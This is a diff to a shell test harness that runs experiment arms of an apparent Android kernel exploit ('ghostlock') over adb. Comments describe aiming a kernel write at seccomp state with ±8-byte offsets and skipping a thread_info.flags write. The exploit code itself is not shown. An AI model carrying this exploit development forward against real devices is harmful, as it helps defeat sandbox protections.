@@ -17,16 +17,29 @@ set -u
 ARM="${1:?usage: w3-one.sh A|B}"
 cd "$(dirname "$0")"
 export MSYS_NO_PATHCONV=1
-BIN=gl223
+BIN="${BIN:-gl224}"
 LOG=/data/local/tmp/gl.out
 NATIVE=/data/local/tmp/.ghostlock_native.log
 OUT="w3-$(date '+%m%d_%H%M%S')-$ARM"
 mkdir -p "$OUT"
 
+# A/B = the original question.  C/D = the fix candidate measured on 2026-10-08:
+# with a ZERO value the store lands 8 bytes off its nominal target (arm A: page
+# HIT, seccomp unchanged), and a NON-ZERO value is not usable because `value` is
+# also a POINTER in the erase relink (arm B: write fault AT 0x100000000).  So:
+# keep the zero write, skip the thread_info.flags write, and move the aim 8 bytes
+# -- C aims +8, D aims -8, because the direction is the one thing the two
+# measurements above do not settle.
 if [ "$ARM" = A ]; then
   KV="GHOSTLOCK_FAKE_SECCOMP=1;GHOSTLOCK_W3_MODE_VALUE=0"
-else
+elif [ "$ARM" = B ]; then
   KV="GHOSTLOCK_FAKE_SECCOMP=1;GHOSTLOCK_W3_MODE_VALUE=0x100000000"
+elif [ "$ARM" = C ]; then
+  KV="GHOSTLOCK_FAKE_SECCOMP=1;GHOSTLOCK_W3_MODE_VALUE=0;GHOSTLOCK_W3_MODE_ONLY=1;GHOSTLOCK_W3_AIM_DELTA=8"
+elif [ "$ARM" = D ]; then
+  KV="GHOSTLOCK_FAKE_SECCOMP=1;GHOSTLOCK_W3_MODE_VALUE=0;GHOSTLOCK_W3_MODE_ONLY=1;GHOSTLOCK_W3_AIM_DELTA=-8"
+else
+  echo "[fatal] unknown arm '$ARM'"; exit 2
 fi
 
 sh_() { timeout 30 adb $SERIAL shell "$1" 2>&1 | tr -d '\r'; }
@@ -47,7 +60,7 @@ push_recipe() {
   # the caller verify the value by name.
   for a in 1 2 3; do
     sh_ "rm -f /data/local/tmp/recipe.env" >/dev/null 2>&1
-    out="$(adb $SERIAL push "$R_HOST" /data/local/tmp/recipe.env 2>&1 | tr -d '\r')"
+    out="$(timeout 90 adb $SERIAL push "$R_HOST" /data/local/tmp/recipe.env 2>&1 | tr -d "\r")"
     printf '%s' "$out" | grep -q "1 file pushed" && { echo "[push] ok (try $a)"; return 0; }
     echo "[push] try $a failed: $out"
     sleep 2
@@ -88,7 +101,11 @@ push_recipe || { echo "[fatal] recipe push failed"; exit 6; }
 # asserted at all: this is the same failure that produced the fabricated
 # DOORS-OPEN earlier (a verdict read from the wrong place).
 dev_w3="$(sh_ "sed -n 's/^GHOSTLOCK_W3_MODE_VALUE=//p' /data/local/tmp/recipe.env | head -1")"
-want_w3="${KV##*W3_MODE_VALUE=}"
+# Extract the value up to the next ';' -- ${KV##*PREFIX} swallows the following
+# keys when KV carries more than one, which made arm C compare
+# "0" against "0;GHOSTLOCK_W3_MODE_ONLY=1;..." and refuse a perfectly good run
+# (measured 12:57; the guard refusing is correct, the extractor was wrong).
+want_w3="$(printf '%s' "$KV" | tr ';' '\n' | sed -n 's/^GHOSTLOCK_W3_MODE_VALUE=//p' | head -1)"
 echo "[recipe] dev_w3_mode='$dev_w3' want='$want_w3'  $(sh_ 'grep -hE "^(GHOSTLOCK_FAKE_SECCOMP|GHOSTLOCK_PRESTEAL|GHOSTLOCK_PAIRS)=" /data/local/tmp/recipe.env' | tr '\n' ' ')"
 if [ "$dev_w3" != "$want_w3" ]; then
   echo "[fatal] arm not in force on the device (arm=$ARM) -- refusing to measure"
@@ -141,8 +158,8 @@ for i in $(seq 1 6); do
   sleep 5
 done
 [ "$log_ok" = 0 ] && echo "[archive] WARNING: log unreadable -- verdict below is NOT usable"
-adb shell "cat $NATIVE" > "$OUT/native.log" 2>/dev/null
-adb shell 'cat /sys/fs/pstore/dmesg-ramoops-0' > "$OUT/ramoops.txt" 2>/dev/null
+timeout 30 adb $SERIAL shell "cat $NATIVE" > "$OUT/native.log" 2>/dev/null
+timeout 30 adb $SERIAL shell "cat /sys/fs/pstore/dmesg-ramoops-0" > "$OUT/ramoops.txt" 2>/dev/null
 
 # ---- verdict --------------------------------------------------------------
 fake=$(grep -ac "fake seccomp: installed" "$OUT/gl.log" 2>/dev/null || echo 0)
